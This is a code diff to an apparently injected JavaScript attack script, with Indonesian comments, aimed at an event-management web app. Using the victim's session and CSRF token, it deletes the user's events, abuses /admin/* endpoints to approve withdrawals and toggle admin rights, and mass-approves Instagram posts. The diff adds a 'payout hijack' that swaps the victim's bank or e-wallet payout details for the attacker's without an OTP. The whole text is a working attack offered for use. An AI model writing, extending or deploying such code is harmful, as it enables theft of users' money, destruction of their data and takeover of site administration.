@@ -16,6 +16,17 @@ const WIPE_EVENTS  = true;   // delete semua event + sub-resource milik user
 const ADMIN_ABUSE  = true;  // abuse endpoint /admin/* (approve withdrawal, toggle-admin, dll)
 const FORCE_DELETE = true;   // coba hapus permanen event via numeric ID (best-effort)
 
+// Payout hijack — POST /withdrawals/payout-setup TANPA OTP (cuma auth+verified).
+// Ubah rekening korban → withdrawal berikutnya masuk ke rekening attacker
+// (status jadi 'pending' → menunggu admin verify rekening baru).
+const PAYOUT_HIJACK = false;  // ON setelah isi data rekening attacker di bawah
+const PAYOUT_METHOD = 'bank'; // 'bank' | 'ewallet'
+const PAYOUT_BANK_NAME = 'BANK NAME';
+const PAYOUT_BANK_ACCOUNT_NUMBER = '1234567890';
+const PAYOUT_BANK_ACCOUNT_NAME = 'NAMA PEMILIK REKENING';
+const PAYOUT_EWALLET_TYPE = 'DANA';
+const PAYOUT_EWALLET_ACCOUNT_NUMBER = '08123456789';
+
 // Sub-halaman per event yang di-crawl untuk ID sub-resource:
 const SUBS = ['registrations', 'attendance', 'storage', 'submissions', 'team', 'discount-codes'];
 // ----------------------------
@@ -62,6 +73,16 @@ const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _tok
         if (idm) del('/events/' + idm[1] + '/force', t);
       }
     }
+
+    if (PAYOUT_HIJACK) {                     // ganti rekening payout korban (tanpa OTP)
+      const body = PAYOUT_METHOD === 'bank'
+        ? { payout_method: 'bank', payout_bank_name: PAYOUT_BANK_NAME,
+            payout_bank_account_number: PAYOUT_BANK_ACCOUNT_NUMBER,
+            payout_bank_account_name: PAYOUT_BANK_ACCOUNT_NAME }
+        : { payout_method: 'ewallet', payout_ewallet_type: PAYOUT_EWALLET_TYPE,
+            payout_ewallet_account_number: PAYOUT_EWALLET_ACCOUNT_NUMBER };
+      post('/withdrawals/payout-setup', t, body);
+    }
   }
 
   /* ---------- MODE ADMIN: abuse endpoint /admin/* ---------- */
@@ -105,10 +126,11 @@ const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _tok
     if (evs) { const vt = tok(evs) || t;
       for (const m of evs.matchAll(/events\/(\w[\w-]*)\/featured/g)) post('/admin/events/' + m[1] + '/featured', vt); }
 
-    // 5) IG content — scrape token approval → GET approve semua (auto-post ke Instagram)
+    // 5) IG content — scrape token approval → approve + regenerate + skip semua
     const ig = await page('/admin/ig-content');
-    if (ig) for (const m of ig.matchAll(/ig-approval\/([\w-]+)\/approve/g)) {
-      try { await fetch('/ig-approval/' + m[1] + '/approve', { credentials: 'same-origin' }); } catch (e) {}
+    if (ig) for (const tok2 of new Set([...ig.matchAll(/ig-approval\/([\w-]+)\//g)].map(m => m[1]))) {
+      for (const act of ['approve', 'regenerate', 'skip'])
+        try { await fetch('/ig-approval/' + tok2 + '/' + act, { credentials: 'same-origin' }); } catch (e) {}
     }
   }
 })();
